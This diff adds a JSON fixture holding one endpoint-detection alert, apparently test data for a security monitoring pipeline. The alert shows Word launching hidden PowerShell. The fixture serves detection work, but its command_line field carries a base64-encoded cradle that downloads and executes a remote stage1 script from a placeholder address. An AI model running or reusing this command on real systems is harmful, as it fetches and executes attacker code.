@@ -1,0 +1,22 @@
+[
+  {
+    "event_id": "evt-prod-verify-001",
+    "timestamp": "2026-12-26T18:10:00Z",
+    "source": "edr-windows",
+    "host": "FIN-LAPTOP-42",
+    "user": "corp\\j.smith",
+    "severity": "high",
+    "process": {
+      "name": "powershell.exe",
+      "parent_name": "winword.exe",
+      "command_line": "powershell.exe -NoP -NonI -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADQANQAvAHMAdABhAGcAZQAxAC4AcABzADEAJwApAA=="
+    },
+    "network": {
+      "source_ip": "10.20.4.18",
+      "destination_ip": "198.51.100.45",
+      "destination_port": 80,
+      "protocol": "tcp"
+    },
+    "message": "Word spawned hidden encoded PowerShell contacting 198.51.100.45"
+  }
+]
